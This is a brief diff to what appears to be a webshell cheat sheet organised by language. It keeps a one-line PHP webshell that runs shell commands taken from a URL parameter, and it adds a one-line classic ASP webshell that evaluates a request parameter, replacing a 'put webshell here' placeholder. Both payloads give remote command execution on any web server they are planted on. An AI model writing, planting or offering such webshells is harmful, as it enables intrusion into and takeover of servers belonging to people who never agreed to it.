@@ -44,9 +44,9 @@ php
 <?php echo shell_exec($_GET['cmd']); ?> // TODO: update this with working webshell, this may not work.
 ```
 
-aspx
+asp
 ```
-TODO: put webshell here
+<% eval request("cmd") %>
 ```
 
 
